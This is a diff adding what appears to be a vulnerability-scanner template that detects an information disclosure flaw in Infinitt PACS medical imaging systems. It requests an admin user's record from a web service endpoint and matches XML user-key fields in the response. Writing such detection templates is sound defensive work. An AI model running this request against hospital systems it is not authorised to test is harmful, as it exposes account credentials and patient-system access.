@@ -1,0 +1,29 @@
+id: infinitt-pacs-info-disclosure
+info:
+  name: Infinitt PACS System - Information Disclosure
+  severity: high
+  tags:
+  - infinitt
+  - disclosure
+  - exposure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/webservices/WebUserLogin.asmx/GetUserInfoByUserID?userID=admin'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <web_user_login>
+    - <USER_KEY>
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/xml
+  - type: status
+    status:
+    - 200
